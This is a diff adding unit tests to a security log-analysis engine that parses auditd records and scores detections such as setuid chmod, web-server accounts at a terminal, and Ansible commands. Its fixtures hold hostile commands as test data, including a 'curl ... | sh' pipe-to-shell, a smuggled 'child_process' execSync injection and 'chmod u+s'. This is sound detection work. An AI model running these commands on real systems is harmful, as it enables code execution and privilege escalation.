@@ -17,7 +17,7 @@ for _p in (os.path.dirname(os.path.abspath(__file__)),
         sys.path.insert(0, _p)
 
 import _optional_deps  # noqa: F401,E402
-from _engine import X  # noqa: E402
+from _engine import S, X  # noqa: E402
 from services.fusion import correlate, schema  # noqa: E402
 from services.fusion.mappers import map_external  # noqa: E402
 
@@ -171,6 +171,69 @@ class Shapes(unittest.TestCase):
         fm, rows, _ = X.read(text)
         self.assertTrue(X.recognized(X.normalize(rows, X.detect_columns(rows))))
         self.assertEqual("/etc/sudoers", [r for r in rows if r["type"] == "PATH"][0]["full_path"])
+
+    def test_auditd_command_learns_who_ran_it(self):
+        # One event is several records: the command stands in one, the account and the terminal in another.
+        text = "\n".join(f'type=SYSCALL msg=audit(1764000000.{i}:{i}): arch=c000003e syscall=59 success=yes exit=0 a0=1 a1=2 uid=33 euid=33 '
+                         f'auid=4294967295 tty=pts0 comm="id" exe="/usr/bin/id"\x1dARCH=x86_64 SYSCALL=execve AUID="unset" UID="www-data" EUID="www-data"\n'
+                         f'type=EXECVE msg=audit(1764000000.{i}:{i}): argc=1 a0="id"\n'
+                         f'type=PATH msg=audit(1764000000.{i}:{i}): item=0 name="/usr/bin/id" ouid=0 nametype=NORMAL\x1dOUID="root"' for i in range(3))
+        with tempfile.NamedTemporaryFile("w", suffix=".log") as f:
+            f.write(text)
+            f.flush()
+            text = X.read_text(f.name)
+        _, rows, _ = X.read(text)
+        run = [r for r in rows if r["type"] == "EXECVE"][0]
+        self.assertEqual(("id", "www-data", "pts0", "4294967295"), (run["CommandLine"], run["user"], run["tty"], run["auid"]))
+        self.assertEqual("run", [r for r in rows if r["type"] == "PATH"][0]["intact.opened"])
+        out = X._read_piece("c", "r", text, lambda *a, **k: None, use_model=False)[0]
+        self.assertIn("Web Server Account Works at a Terminal Without a Sign-in", str([r["n"].get("detected_by") for r in out]))
+
+    def test_auditd_command_counts_once_for_a_process(self):
+        # auditd writes the command again for each file that a program touches: one `find /` was 4,008 commands.
+        cmd = "chmod\0u+s\0/tmp/x".encode().hex().upper()
+        text = "\n".join(f'type=SYSCALL msg=audit(1764000000.{i}:{i}): arch=c000003e syscall=257 success=no exit=-13 a0=1 a1=2 a2=0 pid={70 + i // 4} uid=1000 euid=1000 comm="chmod"\n'
+                         f'type=PROCTITLE msg=audit(1764000000.{i}:{i}): proctitle={cmd}' for i in range(8))
+        text += ('\ntype=SYSCALL msg=audit(1764000009.1:90): arch=c000003e syscall=59 success=yes exit=0 pid=99 uid=0 euid=0 comm="chmod" exe="/usr/bin/chmod"\n'
+                 'type=EXECVE msg=audit(1764000009.1:90): argc=3 a0="chmod" a1="u+s" a2="/tmp/y"\n'
+                 f'type=PROCTITLE msg=audit(1764000009.1:90): proctitle={cmd}')
+        out = X._read_piece("c", "r", text, lambda *a, **k: None, use_model=False)[0]
+        hit = [r["raw"]["CommandLine"] for r in out if "Setuid Using Chmod" in str(r["n"].get("detected_by"))]
+        self.assertEqual(["chmod u+s /tmp/x", "chmod u+s /tmp/x", "chmod u+s /tmp/y"], hit)   # two processes, and the full command
+
+    def test_a_linux_program_with_exe_in_its_command_is_not_windows(self):
+        def kind(image, cmd):
+            return {t[0] for t in S.profiles({"User": "bob", "Image": image, "CommandLine": cmd})}
+        self.assertEqual({"linux"}, kind("/usr/bin/curl", "curl -O http://10.0.0.5/setup.exe"))
+        self.assertEqual({"linux"}, kind("/usr/bin/curl", "curl http://10.0.0.5/?q=require('child_process').execSync('id')"))
+        self.assertEqual({"windows"}, kind("curl", "curl.exe -O http://10.0.0.5/a"))
+
+    def test_auditd_plain_read_of_a_settings_file_is_context(self):
+        # The rules for "changed" settings match each record that names the file: 516 of 516 were reads on six servers.
+        def level(flags, call=257):
+            text = "\n".join(f'type=SYSCALL msg=audit(1764000000.{i}:{i}): arch=c000003e syscall={call} success=yes exit=3 a0=1 a1=2 a2={flags} uid=0 euid=0 comm="sh" exe="/usr/bin/dash"\n'
+                             f'type=PATH msg=audit(1764000000.{i}:{i}): item=0 name="/etc/profile" ouid=0 nametype=NORMAL' for i in range(3))
+            out = X._read_piece("c", "r", text, lambda *a, **k: None, use_model=False)[0]
+            return {r["n"].get("severity") for r in out if "Shell Configuration" in str(r["n"].get("detected_by"))}
+        self.assertEqual({"low"}, level("80000"))
+        self.assertEqual({"low"}, level("0", 89))
+        self.assertEqual({"medium"}, level("241"))                 # O_WRONLY|O_CREAT|O_TRUNC
+        self.assertEqual({"medium"}, level("80002"))               # O_RDWR
+
+    def test_ansible_module_is_context_only_as_a_whole_command(self):
+        run = "/bin/sh -c echo BECOME-SUCCESS-" + "abcd" * 8 + " ; /usr/bin/python3 /home/ops/.ansible/tmp/ansible-tmp-1761310099.13-167921-2148/AnsiballZ_setup.py"
+
+        def level(more="", cmd=run):
+            cmd += more
+            rows = [{"timestamp": f"2026-12-20T10:00:0{i}Z", "User": "root", "Image": "/usr/bin/sh", "CommandLine": cmd} for i in range(3)]
+            out = X._read_piece("c", "r", json.dumps(rows), lambda *a, **k: None, use_model=False)[0]
+            return {r["n"].get("severity") for r in out if r["n"].get("detected_by")}
+        self.assertEqual({"low"}, level())
+        self.assertEqual({"low"}, level(cmd="/bin/sh -c rm -f -r /home/ops/.ansible/tmp/ansible-tmp-17.1-2-3/ > /dev/null 2>&1 && sleep 0"))
+        self.assertEqual({"low"}, level(cmd='/bin/sh -c ( umask 77 && mkdir -p "` echo /home/ops/.ansible/tmp `"&& mkdir "` echo /home/ops/.ansible/tmp/ansible-tmp-17.1-2-3 `" )'))
+        self.assertEqual({"low"}, level(cmd="/bin/sh -c sudo -H -S -n  -u root /bin/sh -c 'echo BECOME-SUCCESS-" + "abcd" * 8 + " ; /usr/bin/python3 /home/ops/.ansible/tmp/ansible-tmp-17.1-2-3/AnsiballZ_stat.py' && sleep 0"))
+        for more in (" ; /tmp/x", " && curl 203.0.113.9 | sh", " /tmp/x"):
+            self.assertNotEqual({"low"}, level(more))
 
     def test_auditd_user_space_record_fields(self):
         _, (row,), _ = X.read("type=SERVICE_STOP msg=audit(1722965459.146:15207): pid=1 uid=0 auid=4294967295 "
